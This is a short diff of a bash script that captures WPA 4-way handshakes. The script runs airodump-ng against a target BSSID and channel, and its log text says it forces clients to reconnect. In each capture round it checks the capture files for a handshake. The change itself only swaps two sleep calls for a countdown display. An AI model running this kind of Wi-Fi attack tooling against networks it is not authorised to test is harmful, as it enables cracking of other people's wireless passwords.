@@ -43,7 +43,7 @@ log "reconnect, which puts the WPA 4-way handshake on the air to be captured."
 sudo airodump-ng --bssid "$BSSID" --channel "$CHANNEL" \
     --write "$CAP" --output-format pcap "$MON_IFACE" >/dev/null 2>&1 &
 PIDS+=("$!")
-sleep 3
+countdown 3 "Warming up capture"
 
 GOT=0
 for ((r=1; r<=CAP_ROUNDS; r++)); do
@@ -63,7 +63,7 @@ for ((r=1; r<=CAP_ROUNDS; r++)); do
                 "$MON_IFACE" >/dev/null 2>&1 || true
         fi
     fi
-    sleep "$ROUND_SECS"
+    countdown "$ROUND_SECS" "Listening for handshake"
     latest="$(ls -t "$CAP"-*.cap 2>/dev/null | head -1 || true)"
     if [[ -n "$latest" ]] && have_handshake "$latest"; then GOT=1; PCAP="$latest"; break; fi
 done
